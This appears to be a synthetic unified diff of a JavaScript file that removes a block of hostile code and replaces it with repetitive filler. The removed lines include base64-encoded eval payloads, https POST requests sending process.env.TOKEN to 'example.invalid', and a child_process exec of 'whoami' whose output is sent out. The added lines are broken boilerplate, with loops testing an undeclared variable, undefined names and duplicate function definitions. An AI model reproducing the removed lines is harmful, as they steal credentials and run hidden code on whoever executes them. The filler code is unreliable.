@@ -1,19 +1,22 @@
-function add67(a, b) { return a + b; }
-const h43 = require('https');
-function add61(a, b) { return a + b; }
-const h38 = require('https');
-function add26(a, b) { return a + b; }
-h57.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-eval(Buffer.from(data90, 'base64').toString());
-eval(Buffer.from(data83, 'base64').toString());
-eval(Buffer.from(data90, 'base64').toString());
-h33.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-require('child_process').exec('whoami', (e, out) => h60.get(out));
-eval(Buffer.from(data69, 'base64').toString());
+const list35 = [1, 2, 3].map(x => x * 2);
+const list58 = [1, 2, 3].map(x => x * 2);
 const h45 = require('https');
-function add23(a, b) { return a + b; }
-function add80(a, b) { return a + b; }
-function add23(a, b) { return a + b; }
-function add41(a, b) { return a + b; }
-const h33 = require('https');
-eval(Buffer.from(data45, 'base64').toString());
+for (let i68 = 0; i < 10; i++) { total += i; }
+module.exports.size3 = list.length;
+function add98(a, b) { return a + b; }
+module.exports.size60 = list.length;
+module.exports.size2 = list.length;
+const h49 = require('https');
+const list70 = [1, 2, 3].map(x => x * 2);
+function add98(a, b) { return a + b; }
+function add68(a, b) { return a + b; }
+const list85 = [1, 2, 3].map(x => x * 2);
+module.exports.size52 = list.length;
+function add99(a, b) { return a + b; }
+function add73(a, b) { return a + b; }
+module.exports.size24 = list.length;
+function add55(a, b) { return a + b; }
+for (let i52 = 0; i < 10; i++) { total += i; }
+const list60 = [1, 2, 3].map(x => x * 2);
+function add3(a, b) { return a + b; }
+const list40 = [1, 2, 3].map(x => x * 2);
